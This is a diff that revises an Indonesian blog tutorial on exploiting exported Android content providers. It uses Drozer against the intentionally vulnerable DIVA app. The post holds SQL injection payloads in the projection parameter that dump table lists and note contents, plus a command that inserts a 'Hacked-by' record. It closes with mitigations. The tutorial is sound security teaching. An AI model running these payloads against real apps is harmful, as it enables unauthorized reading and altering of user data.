@@ -1,9 +1,9 @@
 ---
 title: Hacking Risks in Android Content Providers
 date: '2024-05-20T21:58:20+07:00'
-lastmod: '2024-05-20T22:09:55+07:00'
+lastmod: '2026-12-14T03:00:00+07:00'
 url: /hacking-risks-in-android-content-providers/
-author: Danang Avan M
+author: Danang Avan Maulana
 categories:
 - Android
 - Infosec
@@ -13,7 +13,7 @@ tags:
 - Infosec
 - Mobile Pentest
 - SQL Injection
-description: (Content Providers) di Android adalah komponen yang mengelola akses ke sekumpulan data yang terstruktur. Mereka mengenkapsulasi data dan…
+description: 'Risiko keamanan content provider di Android, mulai dari content URI, eksploitasi provider yang diekspor dan SQL injection dengan Drozer di aplikasi DIVA, hingga mitigasinya.'
 wp_id: 4665
 cover:
   image: Black-Modern-Cryptocurrency-Presentation.png
@@ -23,29 +23,24 @@ authors:
 - dalpan
 ---
 
-(Content Providers) di Android adalah komponen yang mengelola akses ke sekumpulan data yang terstruktur. Mereka mengenkapsulasi data dan menyediakan antarmuka yang baik untuk aplikasi, menawarkan cara bagi aplikasi untuk berbagi data dengan aplikasi lain dan mengelola akses ke data mereka dengan aman. Dalam konteks keamanan, Content Providers di Android memainkan peran penting dalam memastikan bahwa data yang dikelola oleh aplikasi tetap aman dan hanya dapat diakses oleh entitas yang berwenang.
+*Content provider* di Android adalah komponen yang mengelola akses ke sekumpulan data terstruktur. Content provider membungkus data aplikasi dan menyediakan antarmuka standar agar data itu bisa dibagikan ke aplikasi lain. Dari sisi keamanan, content provider menentukan siapa saja yang boleh membaca atau mengubah data tersebut, sehingga salah konfigurasi bisa langsung membocorkan data.
 
 **Content URI (Uniform Resource Identifier)**
 
-Konsep dasar dari Content Providers adalah Content URI (Uniform Resource Identifier). URI digunakan sebagai string query untuk mendapatkan data dari sumber konten.
+Konsep dasar content provider adalah *content URI*, yaitu alamat untuk mengakses data di sebuah provider.
 
 **Structure of a Content URI: content://authority/optionalPath/optionalID**
 
-Rincian tentang berbagai komponen Content URI  tercantum di bawah ini:
+Bagian-bagian content URI:
 
-- content:// Bagian wajib dari URI yang menunjukkan bahwa URI yang diberikan adalah URI Konten.
-- authority Menyiratkan nama content provider, seperti kontak, browser, dll. Bagian ini harus unik untuk setiap content provider.
-- optionalPath Mendeskripsikan jenis data yang disediakan oleh content provider. Ini penting karena komponen ini memungkinkan content provider untuk mendukung berbagai bentuk data, seperti file audio dan video.
-- optionalID Ini adalah nilai numerik yang digunakan saat mengakses catatan tertentu. Jika ID muncul dalam URI, itu adalah URI berbasis id; jika tidak, itu adalah URI berbasis direktori.
+- `content://`: bagian wajib yang menandakan URI ini adalah content URI.
+- `authority`: nama unik content provider, misalnya `com.android.contacts`.
+- `optionalPath`: jenis data atau tabel yang diakses, misalnya `notes`.
+- `optionalID`: angka untuk mengakses satu baris data tertentu. Jika ada ID, URI menunjuk satu baris; jika tidak, URI menunjuk seluruh kumpulan data.
 
-Operasi dalam Content Providers mendukung empat operasi dasar: Create, Read, Update, dan Delete. Ini umumnya disebut sebagai operasi CRUD.
+Content provider mendukung empat operasi dasar (CRUD): *create* (`insert()`), *read* (`query()`), *update* (`update()`), dan *delete* (`delete()`).
 
-- Create : Operasi pembuatan data dalam content provider.
-- Read : Untuk mendapatkan informasi dari sumber konten.
-- Update : Untuk melakukan perubahan pada data yang ada.
-- Delete : Untuk menghapus data yang ada dari penyimpanan.
-
-Berikut adalah contoh bagaimana sebuah aplikasi dapat mendefinisikan dan menggunakan Content Provider :
+Contoh deklarasi content provider di manifest:
 
 ```
 <provider
@@ -55,7 +50,7 @@ android:permission="com.example.provider.PERMISSION"
 android:exported="false"/>
 ```
 
-Dan contoh kode untuk mengakses data melalui Content Provider :
+Contoh kode untuk mengakses data lewat content provider:
 
 ```
 Uri uri = Uri.parse("content://com.example.provider/data");
@@ -70,11 +65,11 @@ cursor.close();
 
 ### Exploiting the Exported Content Providers
 
-Untuk praktik, saya akan menggunakan aplikasi [DIVA](https://github.com/payatu/diva-android) dan [Drozer](https://github.com/WithSecureLabs/drozer/). Berikut adalah langkah-langkah yang perlu diikuti:
+Untuk praktik, saya memakai aplikasi [DIVA](https://github.com/payatu/diva-android) dan [Drozer](https://github.com/WithSecureLabs/drozer/). Langkah-langkahnya:
 
 **Step 1: Getting Information about the Application**
 
-Pertama, kita akan mendapatkan informasi tentang aplikasi DIVA menggunakan perintah `app.package.attacksurface` untuk melihat content provider yang diekspor.
+Pertama, lihat *attack surface* aplikasi DIVA, termasuk content provider yang diekspor, dengan modul `app.package.attacksurface`.
 
 ```
 run app.package.attacksurface jakhar.aseem.diva
@@ -84,7 +79,7 @@ run app.package.attacksurface jakhar.aseem.diva
 
 **Step 2: Exploit Exported Content Providers**
 
-Setelah mengetahui bahwa ada satu content provider yang diekspor, kita akan menggunakan modul `app.provider.info` untuk mengetahui lebih banyak informasi.
+Ada satu content provider yang diekspor. Detailnya bisa dilihat dengan modul `app.provider.info`, termasuk apakah ada permission baca/tulis yang melindunginya:
 
 ```
 run app.provider.info -a jakhar.aseem.diva
@@ -94,7 +89,7 @@ run app.provider.info -a jakhar.aseem.diva
 
 **Step 3: Obtaining Data from Content Sources**
 
-Untuk mendapatkan data dari sumber konten, kita akan menggunakan modul Drozer `scanner.provider.finduris` untuk menemukan URI yang dapat kita query.
+Cari content URI yang bisa di-query dengan modul `scanner.provider.finduris`.
 
 ```
 run scanner.provider.finduris -a jakhar.aseem.diva
@@ -104,7 +99,7 @@ run scanner.provider.finduris -a jakhar.aseem.diva
 
 **Step 4: Query URI**
 
-Untuk meng-query salah satu URI, kita menggunakan modul `app.provider.query` dari Drozer. Dalam contoh ini, kita akan mengekspos informasi penting yang tersedia.
+Query salah satu URI dengan modul `app.provider.query`. Di sini seluruh isi catatan bisa dibaca oleh aplikasi mana pun:
 
 ```
 run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/
@@ -112,18 +107,16 @@ run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/
 
 **Step 5: Looking for SQL Injection in Content Providers**
 
-Untuk mencari celah SQL Injection pada content provider, kita dapat menggunakan modul `scanner.provider.injection` dari Drozer. Modul ini akan memeriksa titik injeksi dalam “projection” dan “selection”.
+Untuk mencari SQL injection di content provider, gunakan modul `scanner.provider.injection`. Modul ini memeriksa dua titik injeksi, yaitu parameter *projection* (kolom yang dipilih) dan *selection* (kondisi `WHERE`).
 
 ```
 run scanner.provider.injection -a jakhar.aseem.diva
 ```
 
 ![](Screenshot_56.png)  
-**Catatan:** “Projection” dan “selection” adalah dua titik injeksi yang menarik untuk diperiksa.
-
 **Step 6: Checking Exposed SQL Tables**
 
-Kita dapat memeriksa tabel SQL yang terekspos dengan melakukan query SQL menggunakan modul `app.provider.query` dari Drozer.
+Uji secara manual dengan menyisipkan tanda kutip di projection:
 
 ```
 run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/ --projection "'"
@@ -131,7 +124,7 @@ run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/
 
 ![](Screenshot_57.png)
 
-Jika terdapat celah SQL Injection, kita akan melihat hasil yang menunjukkan bahwa database rentan terhadap SQL Injection. Untuk melihat semua tabel, kita dapat menjalankan query berikut:
+Jika muncul error SQLite, berarti input projection masuk langsung ke query, alias rentan SQL injection. Untuk melihat semua tabel di database:
 
 ```
 run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/ --projection "* FROM SQLITE_MASTER WHERE type='table';--"
@@ -139,7 +132,7 @@ run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/
 
 **Alternative : Checking All SQL Tables**
 
-Kita juga bisa menggunakan modul Drozer `scanner.provider.sqltables` yang memungkinkan kita untuk memeriksa semua tabel SQL dalam database server.
+Cara lain, gunakan modul `scanner.provider.sqltables` untuk mendaftar semua tabel yang bisa diakses lewat injeksi.
 
 ```
 run scanner.provider.sqltables -a jakhar.aseem.diva
@@ -148,7 +141,7 @@ run scanner.provider.sqltables -a jakhar.aseem.diva
 ![](Screenshot_59.png)
 
 **Step 7: Extracting Data from Tables**  
-Menggunakan modul `app.provider.query` dengan URI dan query SQL, kita dapat mengekstrak data dari tabel. Contoh ini mengekstrak data dari tabel “notes”.
+Dengan `app.provider.query` dan payload SQL, kita bisa mengambil isi tabel mana pun. Contoh ini mengambil isi tabel `notes`.
 
 ```
 run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/ --projection "* FROM notes--"
@@ -156,11 +149,11 @@ run app.provider.query content://jakhar.aseem.diva.provider.notesprovider/notes/
 
 ![](Screenshot_60.png)
 
-**Catatan:** Secara default, operasi CRUD dapat diterapkan pada semua tabel yang parameternya “exported” disetel ke true.
+**Catatan:** jika content provider diekspor tanpa `readPermission` dan `writePermission`, aplikasi mana pun bisa melakukan seluruh operasi CRUD yang diimplementasikan provider tersebut. Pada aplikasi yang menargetkan Android 4.1 (API 16) ke bawah, content provider bahkan diekspor secara default.
 
 ### **Inserting Data into the Database Using Content Provider**
 
-Sekarang kita tahu bahwa database content provider memiliki akses CRUD, kita akan menyisipkan ID baru, judul, dan catatan ke dalam content provider dengan perintah berikut,
+Karena provider ini juga mengizinkan operasi tulis, kita bisa menyisipkan catatan baru:
 
 ```
 run app.provider.insert content://jakhar.aseem.diva.provider.notesprovider/notes/ --string _id 7 --string title Test --string note Hacked-by-Tegalsec
@@ -168,10 +161,10 @@ run app.provider.insert content://jakhar.aseem.diva.provider.notesprovider/notes
 
 ### Mitigasi
 
-Untuk melindungi content provider dari potensi eksploitasi, pertimbangkan langkah-langkah mitigasi berikut:
+Langkah mitigasi untuk melindungi content provider:
 
-**Specify `android:exported=false` in Manifest:**  
-Jika Content Provider hanya digunakan oleh aplikasi, tetapkan `android:exported=false` di dalam file `AndroidManifest.xml`. Ini mencegah aplikasi lain mengakses Content Provider.
+**Specify `android:exported=false` in Manifest:**  
+Jika content provider hanya dipakai internal, set `android:exported="false"` di `AndroidManifest.xml` agar aplikasi lain tidak bisa mengaksesnya. Untuk berbagi data sementara ke aplikasi lain, gunakan `android:grantUriPermissions` dan flag `FLAG_GRANT_READ_URI_PERMISSION`.
 
 ```
 <provider
@@ -181,7 +174,7 @@ android:exported="false"/>
 ```
 
 **Determine CRUD Permission :**  
-Jika berniat mengekspor Content Provider, tentukan satu atau lebih izin untuk operasi CRUD.
+Jika content provider memang harus diekspor, tetapkan permission untuk operasi baca dan tulis:
 
 ```
 <provider
@@ -193,7 +186,7 @@ android:writePermission="com.example.WRITE_PERMISSION"/>
 ```
 
 **Use `android:protectionLevel` with “Signature” Protection :**  
-Untuk mentransmisikan data antara aplikasi, gunakan atribut `android:protectionLevel` yang disetel ke proteksi “signature”.
+Jika data hanya dibagikan ke aplikasi buatan developer yang sama, definisikan permission dengan `android:protectionLevel="signature"`, sehingga hanya aplikasi yang ditandatangani dengan sertifikat yang sama yang mendapat izin.
 
 ```
 <permission
@@ -205,7 +198,7 @@ android:protectionLevel="signature"/>
 ```
 
 **Gunakan Metode Query yang Diparameterisasi:**  
-Untuk mengurangi potensi SQL injection dari sumber yang tidak dipercaya, gunakan metode query yang diparameterisasi seperti `query()`, `update()`, dan `delete()` saat melakukan query pada Content Provider.
+Di sisi provider, jangan menyusun query dengan menggabungkan string dari projection atau selection. Gunakan *selection arguments* (`?`) untuk nilai, dan `SQLiteQueryBuilder` dengan `setStrict(true)` serta `setProjectionMap()` agar hanya kolom yang diizinkan yang bisa dipilih. Dari sisi pemanggil, contohnya seperti ini:
 
 ```
 Cursor cursor = getContentResolver().query(
@@ -217,7 +210,7 @@ null
 );
 ```
 
-Referensi :
+Referensi:
 
 [Android Hacking – Exploiting Content Providers (payatu.com)](https://payatu.com/blog/exploiting-content-providers/)
 
